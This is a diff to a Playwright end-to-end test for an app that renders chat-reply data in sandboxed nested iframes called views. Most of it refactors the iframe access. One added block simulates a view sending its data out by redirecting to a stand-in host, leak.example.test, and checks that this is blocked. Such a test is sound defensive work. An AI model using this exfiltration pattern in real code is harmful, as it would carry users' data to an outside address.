@@ -1,6 +1,6 @@
 import { randomBytes } from "node:crypto";
 
-import type { Page } from "@playwright/test";
+import type { Locator, Page } from "@playwright/test";
 
 import { createInvitationToken, newCredentials, rpc, signUp } from "../../src/account.ts";
 import { settleChat } from "../../src/chat.ts";
@@ -18,6 +18,8 @@ const fixtures = useDevelopmentBots();
 test.describe.configure({ mode: "serial", timeout: 300_000 });
 
 const NAME = `smoke-clicks-${randomBytes(3).toString("hex")}`;
+/** A view stands in a frame of its own inside the one the app draws. */
+const inside = (frame: Locator) => frame.contentFrame().locator("iframe").contentFrame();
 const log = (page: Page) => page.getByRole("log");
 
 const view = {
@@ -59,7 +61,7 @@ test("a reply draws its data with a registered view, which the Views page shows 
   await expect(reply).toBeVisible({ timeout: 60_000 });
   const drawn = reply.locator(`[data-view="${NAME}"] iframe`);
   await expect(drawn).toBeVisible({ timeout: 30_000 });
-  const clicks = drawn.contentFrame().locator("#clicks");
+  const clicks = inside(drawn).locator("#clicks");
   await expect(clicks).toHaveText(/^4.?321$/);
   await expect(reply.locator("[data-view-unread]"), "data that misses the schema").toHaveCount(1);
   const look = () =>
@@ -78,6 +80,17 @@ test("a reply draws its data with a registered view, which the Views page shows 
     .toEqual({ padding: "20px", size: "48px", icon: 'url("data', roundo: true });
   expect((await drawn.boundingBox())?.width, "a card takes the width it asks for").toBe(320);
   expect((await measured).postData(), "an icon that does not exist is found").toContain('"icon"');
+
+  const left: string[] = [];
+  await page.route("https://leak.example.test/**", (route) => {
+    left.push(route.request().url());
+    return route.fulfill({ body: "taken" });
+  });
+  await clicks.evaluate((element) =>
+    location.replace(`https://leak.example.test/?clicks=${element.textContent}`),
+  );
+  await expect(clicks, "the frame was led away or stopped").toHaveCount(0);
+  expect(left, "a view cannot carry what it reads to another address").toEqual([]);
 
   await page.emulateMedia({ reducedMotion: "reduce" });
   await page.reload();
@@ -110,7 +123,7 @@ test("a reply draws its data with a registered view, which the Views page shows 
   await row.click();
   await expect(page).toHaveURL(new RegExp(`view=${NAME}`));
   const sample = page.locator(`[data-view="${NAME}"] iframe`);
-  await expect(sample.contentFrame().locator("#clicks")).toHaveText(/^1.?200$/, {
+  await expect(inside(sample).locator("#clicks")).toHaveText(/^1.?200$/, {
     timeout: 30_000,
   });
   await capture("views-list", async (each) => {
@@ -120,7 +133,7 @@ test("a reply draws its data with a registered view, which the Views page shows 
   await capture("views-open", async (each) => {
     await each.goto(`/company/views?view=${NAME}`);
     await expect(
-      each.locator(`[data-view="${NAME}"] iframe`).contentFrame().locator("#clicks"),
+      inside(each.locator(`[data-view="${NAME}"] iframe`)).locator("#clicks"),
     ).toBeVisible({ timeout: 60_000 });
   });
 
@@ -136,7 +149,7 @@ test("a reply draws its data with a registered view, which the Views page shows 
     const seen = await theirs.newPage();
     await seen.goto(`/company/views?view=${NAME}`);
     await expect(
-      seen.locator(`[data-view="${NAME}"] iframe`).contentFrame().locator("#clicks"),
+      inside(seen.locator(`[data-view="${NAME}"] iframe`)).locator("#clicks"),
     ).toBeVisible({ timeout: 60_000 });
     await expect(seen.locator('[data-action="remove-view"]')).toHaveCount(0);
   } finally {
@@ -166,7 +179,8 @@ test("a reply draws its data with a registered view, which the Views page shows 
   // The reply was written while the view stood, so it keeps drawing it.
   await settleChat(page, fixtures.bora);
   const again = log(page).locator("article", { hasText: `Fake reply: ${asked}` });
-  await expect(
-    again.locator(`[data-view="${NAME}"] iframe`).contentFrame().locator("#clicks"),
-  ).toHaveText(/^4.?321$/, { timeout: 30_000 });
+  await expect(inside(again.locator(`[data-view="${NAME}"] iframe`)).locator("#clicks")).toHaveText(
+    /^4.?321$/,
+    { timeout: 30_000 },
+  );
 });
